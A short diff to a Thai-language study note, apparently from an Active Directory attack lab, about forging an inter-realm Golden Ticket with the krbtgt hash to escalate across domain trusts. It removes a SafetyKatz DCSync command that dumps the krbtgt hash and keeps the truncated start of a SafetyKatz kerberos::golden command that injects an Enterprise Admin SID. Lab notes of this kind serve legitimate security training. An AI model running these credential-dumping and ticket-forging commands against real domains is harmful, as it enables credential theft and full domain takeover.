@@ -23,9 +23,11 @@
 
 **วิธีที่ 1: krbtgt Hash — หลอก dollarcorp KDC ให้ออก inter-realm TGT จริงๆ**
 
+###  **Step 1**
+- ทำ [[DCSync]] ก่อน
+
+###  **Step 2**
 ```powershell
-# Step 1 - DCSync ดึง krbtgt hash
-SafetyKatz.exe "lsadump::dcsync /user:dcorp\krbtgt" "exit"
 # Step 2 - Forge Golden Ticket + ยัด EA SID เข้าไป
 C:\AD\Tools\Loader.exe -path C:\AD\Tools\SafetyKatz.exe -args "kerberos::golden 
   /user:Administrator 
